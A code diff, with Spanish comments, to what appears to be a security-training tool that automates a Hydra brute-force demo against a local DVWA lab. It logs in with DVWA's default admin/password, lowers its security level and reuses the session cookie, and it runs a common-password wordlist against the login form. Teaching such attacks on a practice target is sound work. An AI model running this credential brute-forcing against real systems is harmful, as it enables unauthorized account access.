@@ -29,11 +29,43 @@ TOR_CHECK = 'https://check.torproject.org/api/ip'
 _WORDLIST = ('password', '123456', 'admin', 'letmein', 'qwerty', 'dvwa', 'test', 'root', 'changeme', '12345678')
 
 
+def _dvwa_login(base_url, timeout=8):
+    """Entra en tu DVWA local con sus credenciales de fábrica (admin/password, las mismas que ya
+    enseña «Abrir» en Campo de tiro) y pone la seguridad en 'low', para que el reto de fuerza bruta
+    funcione de verdad. Sin esto, DVWA te manda siempre a login.php y Hydra solo prueba contra esa
+    página, nunca contra el formulario vulnerable. Devuelve la cookie de sesión, o None si no pudo."""
+    import http.cookiejar
+    import urllib.error
+    import urllib.parse
+    import urllib.request
+    jar = http.cookiejar.CookieJar()
+    opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(jar))
+
+    def _token(html):
+        m = re.search(r"name=['\"]user_token['\"]\s+value=['\"]([0-9a-f]+)['\"]", html)
+        return m.group(1) if m else ''
+
+    try:
+        html = opener.open(base_url + '/login.php', timeout=timeout).read().decode('utf-8', 'replace')
+        data = urllib.parse.urlencode({'username': 'admin', 'password': 'password', 'Login': 'Login', 'user_token': _token(html)}).encode()
+        opener.open(base_url + '/login.php', data=data, timeout=timeout)
+        sec_html = opener.open(base_url + '/security.php', timeout=timeout).read().decode('utf-8', 'replace')
+        data2 = urllib.parse.urlencode({'security': 'low', 'seclev_submit': 'Submit', 'user_token': _token(sec_html)}).encode()
+        opener.open(base_url + '/security.php', data=data2, timeout=timeout)
+    except (OSError, urllib.error.URLError):
+        return None
+    cookie = '; '.join(f'{c.name}={c.value}' for c in jar if c.name in ('PHPSESSID', 'security'))
+    return cookie if 'PHPSESSID' in cookie else None
+
+
 def _dvwa_hydra(target):
     host = seg.host_of(target)
-    port = 8080 if ':8080' in target or True else 80
+    base_url = 'http://' + host + ':8080' if ':8080' not in host else 'http://' + host
     user_list = '/tmp/.nimbo-legacy-users'
     pass_list = '/tmp/.nimbo-legacy-pass'
+    cookie = _dvwa_login(base_url)
+    if not cookie:
+        return None
     try:
         from pathlib import Path
         Path(user_list).write_text('admin\n')
@@ -53,7 +85,10 @@ def _dvwa_hydra(target):
             Path(pass_list).write_text('\n'.join(_WORDLIST) + '\n')
     except OSError:
         return None
-    form = '/vulnerabilities/brute/:username=^USER^&password=^PASS^&Login=Login:Login failed'
+    # mensaje real de DVWA cuando falla el login en Brute Force (con la cookie de sesión ya puesta,
+    # para llegar a la página vulnerable y no a login.php)
+    form = (f'/vulnerabilities/brute/:username=^USER^&password=^PASS^&Login=Login'
+            f':Username and/or password incorrect.:H=Cookie: {cookie}')
     return ['hydra', '-L', user_list, '-P', pass_list, '-s', '8080', host, 'http-get-form', form]
 
 
@@ -78,7 +113,7 @@ def plan(exe, target):
             return {'ok': False, 'motivo': 'Hydra necesita saber el formulario de login. La demo está armada para tu laboratorio DVWA: levántalo en Campo de tiro y elige su dirección (127.0.0.1:8080).', 'argv': [], 'style': style}
         cmd = _dvwa_hydra(target)
         if not cmd:
-            return {'ok': False, 'motivo': 'No he podido preparar la lista de contraseñas.', 'argv': [], 'style': style}
+            return {'ok': False, 'motivo': 'No he podido entrar en tu DVWA (admin/password) para dejarlo listo. ¿Está levantado en Campo de tiro?', 'argv': [], 'style': style}
         return {'ok': True, 'motivo': 'Lanzando la demo de fuerza bruta contra tu DVWA…', 'argv': cmd, 'style': style}
     out = seg.raw(exe, target)
     return {**out, 'style': style}
